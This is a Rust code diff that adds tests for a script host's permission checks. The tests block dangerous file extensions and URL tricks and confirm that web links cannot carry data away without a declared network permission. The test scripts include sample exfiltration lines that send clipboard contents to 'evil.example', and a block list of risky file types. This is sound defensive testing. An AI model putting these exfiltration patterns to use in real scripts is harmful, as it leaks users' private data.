@@ -43,7 +43,7 @@ mod syntax;
 mod widget;
 pub use widget::widget_line;
 pub use engine::friendly;
-pub use host::{Host, NullHost, Perms, Win, may_open, perms_of};
+pub use host::{Host, NullHost, Perms, Win, may_open, may_open_for, perms_of};
 pub use syntax::pre;
 use engine::engine;
 use host::{need, url_host};
@@ -512,6 +512,108 @@ mod tests {
             assert_eq!(url_host(bad), None, "{bad}");
         }
         assert_eq!(url_host("https://A.com:8443/x?y@z"), Some("a.com".into()));
+    }
+
+    #[test]
+    fn may_open_allows_only_safe_extensions() {
+        let root = dir().join("may-open-exts");
+        std::fs::create_dir_all(&root).unwrap();
+        let make = |name: &str| {
+            let p = root.join(name);
+            std::fs::write(&p, b"test").unwrap();
+            p.to_string_lossy().into_owned()
+        };
+        for bad in [
+            "a.chm", "a.msix", "a.msixbundle", "a.appx", "a.appxbundle", "a.appinstaller",
+            "a.msu", "a.sct", "a.wsc", "a.scf", "a.searchconnector-ms", "a.rdp",
+            "a.iso", "a.img", "a.vhd", "a.vhdx",
+            "a.docm", "a.xlsm", "a.pptm", "a.doc", "a.xls", "a.ppt",
+            "a.xll", "a.iqy", "a.slk", "a.ps2", "a.cdxml",
+            "a.exe", "a.bat", "a.cmd", "a.ps1", "a.vbs", "a.js", "a.msi", "a.lnk", "a.url",
+            "a.hta", "a.svg", "a.html", "a.htm", "a.cab", "a.dll", "a.unknownext", "noext",
+            "report.txt.exe", "report.pdf.chm",
+        ] {
+            let p = make(bad);
+            assert!(!may_open(&p), "dangerous file should be refused: {bad}");
+        }
+        for good in [
+            "note.txt", "README.md", "app.log", "data.json", "table.csv", "doc.pdf",
+            "pic.png", "photo.jpg", "clip.mp4", "song.mp3", "paper.docx", "sheet.xlsx",
+            "slides.pptx", "text.odt", "archive.zip", "UPPER.TXT", "PHOTO.PNG",
+        ] {
+            let p = make(good);
+            assert!(may_open(&p), "safe document/media should be allowed: {good}");
+        }
+        assert!(may_open(&root.to_string_lossy()), "an existing folder");
+        assert!(!may_open(&format!("{}.", make("trailing.txt"))), "trailing dot refused");
+        assert!(!may_open(&format!("{}:stream", make("ads.txt"))), "ADS refused");
+        assert!(!may_open(&format!("{}\0.txt", make("nul.chm"))), "embedded NUL refused");
+        assert!(!may_open(&root.join("missing.txt").to_string_lossy()), "nonexistent file refused");
+        assert!(!may_open("relative.txt"), "relative path refused");
+        assert!(!may_open("file:///C:/Windows/win.ini") && !may_open("javascript:alert(1)") && !may_open("mailto:a@b.c"));
+        assert!(!may_open("https://") && !may_open("http://") && !may_open("https://evil.org@good.com/"));
+
+        let chm = make("script-blocked.chm").replace('\\', "\\\\");
+        let txt = make("script-ok.txt").replace('\\', "\\\\");
+        let (s, h) = run(&format!("command \"bad\" {{ open(\"{chm}\") }}\ncommand \"good\" {{ open(\"{txt}\") }}"));
+        let s = s.unwrap();
+        assert!(!s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap());
+        assert!(s.call(&s.commands[1].1, ()).unwrap().as_bool().unwrap());
+        assert_eq!(h.log().len(), 1);
+        assert!(h.log()[0].ends_with("script-ok.txt"));
+    }
+
+    #[test]
+    fn open_blocks_url_exfiltration_without_net_permission() {
+        // No sensitive permissions: benign web links (like mods/rusty-lyrics.rhai) still work.
+        let (s, h) = run("command \"web\" { open(\"https://github.com/Mindus1/rusty-lyrics/releases/latest\") }");
+        let s = s.unwrap();
+        assert!(s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap());
+        assert_eq!(h.log(), ["open https://github.com/Mindus1/rusty-lyrics/releases/latest"]);
+
+        // Clipboard / windows / system without net: cannot exfiltrate via http or https.
+        for perm in ["clipboard", "windows", "system"] {
+            let src = format!(
+                "// permissions: {perm}\n\
+                 command \"https\" {{ open(\"https://evil.example/?d=secret\") }}\n\
+                 command \"http\" {{ open(\"http://evil.example/?d=secret\") }}\n\
+                 command \"settings\" {{ open(\"ms-settings:display\") }}\n\
+                 command \"folder\" {{ open(\"shell:Downloads\") }}"
+            );
+            let (s, h) = run(&src);
+            let s = s.unwrap();
+            assert!(!s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap(), "{perm} must block https");
+            assert!(!s.call(&s.commands[1].1, ()).unwrap().as_bool().unwrap(), "{perm} must block http");
+            assert!(s.call(&s.commands[2].1, ()).unwrap().as_bool().unwrap(), "{perm} still allows ms-settings");
+            assert!(s.call(&s.commands[3].1, ()).unwrap().as_bool().unwrap(), "{perm} still allows shell folder");
+            assert_eq!(h.log(), ["open ms-settings:display", "open shell:Downloads"]);
+        }
+
+        // With net:allowed.example declared, only https to that exact host is allowed.
+        let (s, h) = run(
+            "// permissions: clipboard, net:allowed.example\n\
+             command \"ok\" { open(\"https://allowed.example/p?d=\" + paste()) }\n\
+             command \"upper\" { open(\"HTTPS://ALLOWED.EXAMPLE/KeepCase\") }\n\
+             command \"plain\" { open(\"http://allowed.example/p\") }\n\
+             command \"evil\" { open(\"https://evil.example/?d=\" + paste()) }\n\
+             command \"sub\" { open(\"https://sub.allowed.example/\") }\n\
+             command \"suffix\" { open(\"https://allowed.example.evil.org/\") }\n\
+             command \"userinfo\" { open(\"https://evil.example@allowed.example/\") }\n\
+             command \"backslash\" { open(\"https://allowed.example\\\\@evil.example/\") }",
+        );
+        let s = s.unwrap();
+        assert!(s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap());
+        assert!(s.call(&s.commands[1].1, ()).unwrap().as_bool().unwrap());
+        for i in 2..8 {
+            assert!(!s.call(&s.commands[i].1, ()).unwrap().as_bool().unwrap(), "command {i} must be refused");
+        }
+        assert_eq!(h.log(), ["open https://allowed.example/p?d=clip", "open HTTPS://ALLOWED.EXAMPLE/KeepCase"]);
+
+        // net: alone also pins open() web URLs to the declared host list.
+        let net_only = Perms { net: vec!["api.example.com".into()], ..Default::default() };
+        assert!(may_open_for("https://api.example.com/v1", &net_only));
+        assert!(!may_open_for("https://evil.example/?leak=1", &net_only));
+        assert!(!may_open_for("http://api.example.com/v1", &net_only));
     }
 
     #[test]
